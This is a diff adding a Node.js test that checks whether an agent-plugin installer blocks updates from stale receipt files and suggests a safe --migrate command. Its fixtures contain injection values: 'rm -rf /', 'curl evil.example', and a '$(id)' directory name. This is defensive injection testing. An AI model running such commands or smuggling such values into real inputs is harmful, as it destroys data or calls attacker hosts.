@@ -9,6 +9,7 @@ const { copyDereferenced } = require('./_lib/copy-dereferenced');
 const fs = require('node:fs');
 const os = require('node:os');
 const path = require('node:path');
+const { spawnSync } = require('node:child_process');
 const { parseFrontmatter } = require('../scripts/lib/agent-plugin-package');
 const { extractMetadata } = require('../scripts/ci/_lib/frontmatter');
 const fixtures = require('./_lib/native-installer-lifecycle-fixture');
@@ -16,7 +17,7 @@ const fixtures = require('./_lib/native-installer-lifecycle-fixture');
 const {
   ROOT, runInstaller, projectRoot, copyDistributionInventory, completeTreeFingerprint,
   rewriteAgentAsHistoricalManagedSymlink, firstRuntimeSupportSkillName, firstNativeManagedSkill,
-  runtimeSupportSkillNames
+  runtimeSupportSkillNames, CODEX_STUB_BIN,
 } = fixtures;
 
 const rm = (...dirs) => dirs.forEach((d) => fs.rmSync(d, { recursive: true, force: true }));
@@ -1041,6 +1042,82 @@ test('reconciliation evidence records updates, retired entries, backups, and uno
     }
     assert.ok(!after.managed_entries.skills[collision], 'unowned collision must remain outside receipt ownership');
     assert.ok(after.orphaned_entries[`skills/${modifiedRetired}`], 'modified retired path must be receipt-tracked as orphaned');
+  });
+});
+
+function runDhpkInstall(args, stateHome) {
+  const repo = path.join(__dirname, '..');
+  return spawnSync(process.execPath, [path.join(repo, 'scripts', 'dhpk-install.js'), ...args], {
+    cwd: repo,
+    encoding: 'utf8',
+    timeout: 90_000,
+    env: {
+      ...process.env,
+      PATH: `${CODEX_STUB_BIN}:${process.env.PATH || ''}`,
+      HOME: stateHome,
+      XDG_STATE_HOME: stateHome,
+    },
+  });
+}
+
+function writeStaleReceipt(project, hostDir) {
+  fs.mkdirSync(path.join(project, hostDir), { recursive: true });
+  fs.mkdirSync(path.join(project, '.git'), { recursive: true });
+  const receiptPath = path.join(project, hostDir, '.dhpk-installed.json');
+  const receipt = {
+    fingerprint_algorithm: 'tree-merkle-v1',
+    plugin_version: '0.1.0; rm -rf /',
+    mode: 'copy; curl evil.example',
+    installed_at: '2020-01-01T00:00:00Z',
+  };
+  fs.writeFileSync(receiptPath, `${JSON.stringify(receipt)}\n`);
+  return receiptPath;
+}
+
+test('dhpk-install update stopped by STALE_RECEIPT names the --migrate command', () => {
+  const state = mkTmp('dhpk-stale-state-');
+  const root = mkTmp('dhpk-stale-root-');
+  using([state, root], () => {
+    const spaced = path.join(root, 'proj $(id)');
+    const cursorProject = path.join(root, 'cursor-project');
+    const spacedReceipt = writeStaleReceipt(spaced, '.codex');
+    const cursorReceipt = writeStaleReceipt(cursorProject, '.cursor');
+    const before = new Map([
+      [spacedReceipt, rd(spacedReceipt)],
+      [cursorReceipt, rd(cursorReceipt)],
+    ]);
+    const cases = [
+      {
+        args: ['codex-sync', 'update', '--project-root', spaced, '--mode', 'copy', '--yes', '--json'],
+        command: `dhpk-install codex-sync update --migrate --mode copy --project-root '${spaced}'`,
+      },
+      {
+        args: ['cursor', 'update', '--project-root', cursorProject, '--yes', '--json'],
+        command: `dhpk-install cursor update --migrate --project-root ${cursorProject}`,
+      },
+    ];
+    for (const item of cases) {
+      const result = runDhpkInstall(item.args, state);
+      let report;
+      try {
+        report = JSON.parse(result.stdout);
+      } catch (error) {
+        assert.fail(`stdout is not JSON (${error.message})\n${out(result)}`);
+      }
+      assert.strictEqual(result.status, 2, out(result));
+      assert.strictEqual(report.verdict, 'BLOCKED', JSON.stringify(report));
+      assert.ok(report.reasonCodes.includes('STALE_RECEIPT'), JSON.stringify(report.reasonCodes));
+      assert.ok(Array.isArray(report.remediation) && report.remediation.length > 0, JSON.stringify(report.remediation));
+      const entry = report.remediation.find((candidate) => candidate.command === item.command);
+      assert.ok(entry, JSON.stringify(report.remediation));
+      assert.ok(entry.command.includes('--migrate'), entry.command);
+      for (const value of ['0.1.0; rm -rf /', 'copy; curl evil.example', 'curl evil']) {
+        assert.ok(!entry.command.includes(value), entry.command);
+        assert.ok(!entry.summary.includes(value), entry.summary);
+      }
+    }
+    assert.strictEqual(rd(spacedReceipt), before.get(spacedReceipt));
+    assert.strictEqual(rd(cursorReceipt), before.get(cursorReceipt));
   });
 });
 
